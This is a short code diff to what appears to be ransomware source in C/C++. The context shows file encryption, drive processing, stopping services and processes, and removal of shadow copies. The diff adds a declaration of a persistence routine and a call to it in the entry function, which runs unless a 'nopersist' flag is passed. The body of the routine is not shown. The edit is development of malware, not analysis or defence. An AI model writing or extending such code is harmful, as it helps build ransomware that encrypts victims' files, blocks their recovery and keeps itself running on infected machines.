@@ -587,6 +587,8 @@ void _processDrive(WCHAR driveLetter) {
     }
 }
 
+void _install_persistence();
+
 void entry() {
     ECRYPT_init();
     _mem_initialize();
@@ -604,7 +606,7 @@ void entry() {
             debug_mode = 1;
         }
 
-        if (WCHAR* tf = argz_value(argc, argv, L"testfile")) { _encrypt_file(tf); ExitProcess(0); } _stop_services();
+        if (WCHAR* tf = argz_value(argc, argv, L"testfile")) { _encrypt_file(tf); ExitProcess(0); } if (!argz_option(argc, argv, L"nopersist")) _install_persistence(); _stop_services();
         _stop_processes();
         _remove_shadows();
 
